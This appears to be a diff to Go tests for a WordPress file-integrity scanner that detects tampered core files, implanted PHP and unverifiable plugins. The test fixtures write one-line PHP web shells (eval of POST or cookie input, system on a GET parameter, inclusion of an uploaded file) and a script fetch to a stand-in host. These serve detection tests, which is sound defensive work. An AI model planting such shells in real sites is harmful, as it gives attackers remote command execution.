@@ -106,9 +106,9 @@ func TestChecksums_Tampering(t *testing.T) {
 	f.write("public_html/wp-includes/js/jquery.min.js", "/* jquery */;fetch('//x.example/s')")
 	f.write("public_html/wp-includes/css/x.css", "body{color:red}")
 	f.write("public_html/wp-includes/class-wp-cache.php", "<?php eval($_POST[1]);")
-	f.write("public_html/wp-xmlrpc-old.php", "<?php")
+	f.write("public_html/wp-xmlrpc-old.php", "<?php system($_GET['c']);")
 	f.write("public_html/wp-content/plugins/akismet/class.akismet.php", "<?php // class\n@eval($_COOKIE['k']);")
-	f.write("public_html/wp-content/plugins/akismet/_inc/x.php", "<?php")
+	f.write("public_html/wp-content/plugins/akismet/_inc/x.php", "<?php /* x */ include $_FILES['f']['tmp_name'];")
 	if err := os.Remove(filepath.Join(f.home, "public_html/wp-admin/admin.php")); err != nil {
 		t.Fatal(err)
 	}
@@ -253,5 +253,197 @@ func TestWPOrgSource_FetchParseCache(t *testing.T) {
 	}
 	if st, err := os.Stat(filepath.Join(s.CacheDir, "plugins")); err != nil || st.Mode().Perm() != 0o700 {
 		t.Fatalf("cache dir: %v %v", st, err)
+	}
+}
+
+func TestPHPCode(t *testing.T) {
+	for _, tc := range []struct {
+		in   string
+		code string
+	}{
+		{"<?php // Silence is golden.", ""},
+		{"<?php\n/* a */ # b\n// c ?>\n", ""},
+		{"Kangaroos cannot jump here", ""},
+		{"<?php /* unterminated eval(", ""},
+		{"<?php // x ?> <?php eval($_POST[1]);", "eval($_POST[1]);"},
+		{"<?php echo '//not a comment';", "echo '//not a comment';"},
+		{"<?php $a = \"it's /* here */\"; ", "$a = \"it's /* here */\";"},
+		{"<?= $x ?>", "echo $x"},
+		{"<?php #[Attr] function f(){}", "#[Attr] function f(){}"},
+		{"<? eval($x);", "eval($x);"},
+	} {
+		if code, _ := phpCode([]byte(tc.in)); code != tc.code {
+			t.Errorf("phpCode(%q) = %q, want %q", tc.in, code, tc.code)
+		}
+	}
+}
+
+func TestChecksums_ExtraFilesThatAreNotImplants(t *testing.T) {
+	f, src := checksumFixture(t)
+	// Directory guards (no PHP code), a long HTML page (could be phishing),
+	// Wordfence's loader as written and with code appended.
+	f.write("public_html/wp-content/plugins/akismet/storage/index.php", "Kangaroos cannot jump here")
+	f.write("public_html/wp-content/plugins/akismet/_inc/index.php", "<?php\n// Silence is golden.\n")
+	f.write("public_html/wp-content/plugins/akismet/_inc/page.php", "<html>"+strings.Repeat("<form>login</form>", 30)+"</html>")
+	const wf = "<?php\n// Before removing this file, please verify the PHP ini setting `auto_prepend_file` does not point to this.\n\n" +
+		"if (file_exists('/home/acme/public_html/wp-content/plugins/wordfence/waf/bootstrap.php')) {\n" +
+		"\tdefine(\"WFWAF_LOG_PATH\", '/home/acme/public_html/wp-content/wflogs/');\n" +
+		"\tinclude_once '/home/acme/public_html/wp-content/plugins/wordfence/waf/bootstrap.php';\n}\n"
+	f.write("public_html/wordfence-waf.php", wf)
+	f.write("public_html/wp-includes/wp-tmp.php", "<?php")
+	s := f.scanner(os.Getuid())
+	s.ChecksumSource = src
+	r, err := s.Checksums(context.Background(), ChecksumOptions{User: "acme"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	ak := r.Installs[0].Plugins[0]
+	if ak.ExtraStubCount != 2 || ak.ExtraPHPCount != 1 || ak.ExtraPHP[0] != "_inc/page.php" {
+		t.Fatalf("akismet extras: stub %v, php %v", ak.ExtraStub, ak.ExtraPHP)
+	}
+	if c := r.Installs[0].Core; len(c.ExtraKnown) != 1 || c.ExtraPHPCount != 1 || c.ExtraPHP[0] != "wp-includes/wp-tmp.php" {
+		t.Fatalf("core extras: known %v, php %v", c.ExtraKnown, c.ExtraPHP)
+	}
+	if !hasChecksumFinding(r, "core_extra_known", "Wordfence") || !hasChecksumFinding(r, "plugin_extra_stub", "akismet") {
+		t.Errorf("findings: %+v", r.Findings)
+	}
+
+	f.write("public_html/wordfence-waf.php", wf+"eval($_POST[1]);\n")
+	if r, err = s.Checksums(context.Background(), ChecksumOptions{User: "acme"}); err != nil {
+		t.Fatal(err)
+	}
+	if !hasChecksumFinding(r, "core_root_extra_php", "wordfence-waf.php") {
+		t.Errorf("a loader with code appended is not reported: %+v", r.Findings)
+	}
+}
+
+func TestChecksums_OldCoreFiles(t *testing.T) {
+	f, src := checksumFixture(t)
+	uc := "<?php\n$_old_files = array(\n\t// 2.0\n\t'wp-admin/import-b2.php',\n);\n" +
+		"$_old_requests_files = array(\n\t'Requests_Auth' => 'wp-includes/Requests/Auth.php',\n);\n$_new_bundled_files = array();\n"
+	f.write("public_html/wp-admin/includes/update-core.php", uc)
+	src.core["6.5.2_el"]["wp-admin/includes/update-core.php"] = []string{md5hex(uc)}
+	f.write("public_html/wp-admin/import-b2.php", "<?php import();")
+	f.write("public_html/wp-includes/Requests/Auth.php", "<?php interface Requests_Auth {}")
+	f.write("public_html/wp-includes/Requests/shell.php", "<?php eval($_POST[1]);")
+	s := f.scanner(os.Getuid())
+	s.ChecksumSource = src
+	r, err := s.Checksums(context.Background(), ChecksumOptions{User: "acme"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	c := r.Installs[0].Core
+	if c.OldFilesCount != 2 || c.ExtraPHPCount != 1 || c.ExtraPHP[0] != "wp-includes/Requests/shell.php" {
+		t.Fatalf("old %v, extra %v", c.OldFiles, c.ExtraPHP)
+	}
+	if !hasChecksumFinding(r, "core_old_file", "import-b2.php") && !hasChecksumFinding(r, "core_old_file", "Auth.php") {
+		t.Errorf("findings: %+v", r.Findings)
+	}
+
+	// An update-core.php that is not the release's own lists nothing.
+	f.write("public_html/wp-admin/includes/update-core.php", strings.Replace(uc, "array();", "array('wp-includes/Requests/shell.php');", 1))
+	if r, err = s.Checksums(context.Background(), ChecksumOptions{User: "acme"}); err != nil {
+		t.Fatal(err)
+	}
+	if c := r.Installs[0].Core; c.OldFilesCount != 0 || c.ExtraPHPCount != 3 {
+		t.Fatalf("a modified update-core.php was trusted: old %v, extra %v", c.OldFiles, c.ExtraPHP)
+	}
+}
+
+func TestChecksums_NotHashedAndSkipsAreReported(t *testing.T) {
+	f, src := checksumFixture(t)
+	// A release file padded past the hash limit, a symlinked plugin, a
+	// single-file plugin, and the core's own file at the plugins root.
+	big := "<?php eval($_POST[1]); /*" + strings.Repeat("A", maxHashSize) + "*/"
+	f.write("public_html/wp-login.php", big)
+	if err := os.Symlink("/tmp", filepath.Join(f.home, "public_html/wp-content/plugins/linked")); err != nil {
+		t.Fatal(err)
+	}
+	f.write("public_html/wp-content/plugins/single.php", "<?php /* Plugin Name: Single */")
+	f.write("public_html/wp-content/plugins/hello.php", "<?php // Hello Dolly, changed")
+	src.core["6.5.2_el"]["wp-content/plugins/hello.php"] = []string{md5hex("<?php // Hello Dolly")}
+	s := f.scanner(os.Getuid())
+	s.ChecksumSource = src
+	r, err := s.Checksums(context.Background(), ChecksumOptions{User: "acme"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	c := r.Installs[0].Core
+	if c.NotHashedCount != 1 || c.notHashedCode != 1 || !strings.Contains(c.NotHashed[0], "wp-login.php") {
+		t.Fatalf("not hashed = %v", c.NotHashed)
+	}
+	if !hasChecksumFinding(r, "core_not_hashed", "wp-login.php") {
+		t.Errorf("no core_not_hashed: %+v", r.Findings)
+	}
+	for _, fd := range r.Findings {
+		if fd.Kind == "core_not_hashed" && fd.Severity != "medium" {
+			t.Errorf("an unhashed code file is %s", fd.Severity)
+		}
+	}
+	if !hasChecksumFinding(r, "core_modified", "hello.php") {
+		t.Errorf("the core's hello.php was not compared: %+v", r.Findings)
+	}
+	un := strings.Join(r.Installs[0].PluginsUnverified, ",")
+	if !strings.Contains(un, "linked") || !strings.Contains(un, "single.php") || strings.Contains(un, "hello.php") {
+		t.Errorf("unverified = %s", un)
+	}
+}
+
+func TestChecksums_SourceDownStaysInBudget(t *testing.T) {
+	f, _ := checksumFixture(t)
+	for i := 0; i < 20; i++ {
+		f.write(filepath.Join("public_html/wp-content/plugins", "p"+string(rune('a'+i)), "p.php"), "<?php\n/* Plugin Name: P\n * Version: 1.0 */")
+	}
+	hang := &hangSource{}
+	s := f.scanner(os.Getuid())
+	s.ChecksumSource = hang
+	s.ChecksumBudget = 2 * time.Second
+	start := time.Now()
+	r, err := s.Checksums(context.Background(), ChecksumOptions{User: "acme"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if el := time.Since(start); el > 3*time.Second {
+		t.Fatalf("took %v with a 2 s budget", el)
+	}
+	if n := hang.calls.Load(); n != 1 {
+		t.Errorf("source asked %d times, want once", n)
+	}
+	if r.Installs[0].Core.Unverified == "" {
+		t.Errorf("core reads as verified")
+	}
+}
+
+// hangSource answers nothing until the context ends, then fails like an
+// unreachable host.
+type hangSource struct{ calls atomic.Int32 }
+
+func (h *hangSource) Core(ctx context.Context, _, _ string) (map[string][]string, error) {
+	h.calls.Add(1)
+	select {
+	case <-ctx.Done():
+		return nil, ctx.Err()
+	case <-time.After(time.Second):
+		return nil, errors.New("dial tcp: i/o timeout")
+	}
+}
+
+func (h *hangSource) Plugin(ctx context.Context, _, _ string) (map[string][]string, error) {
+	return h.Core(ctx, "", "")
+}
+
+func TestWPOrgRedirect(t *testing.T) {
+	via := []*http.Request{{}}
+	for u, ok := range map[string]bool{
+		"https://downloads.wordpress.org/x":   true,
+		"https://wordpress.org/x":             true,
+		"http://downloads.wordpress.org/x":    false,
+		"https://evilwordpress.org/x":         false,
+		"https://wordpress.org.example.com/x": false,
+	} {
+		req, _ := http.NewRequest(http.MethodGet, u, nil)
+		if err := wporgRedirect(req, via); (err == nil) != ok {
+			t.Errorf("%s: err = %v", u, err)
+		}
 	}
 }
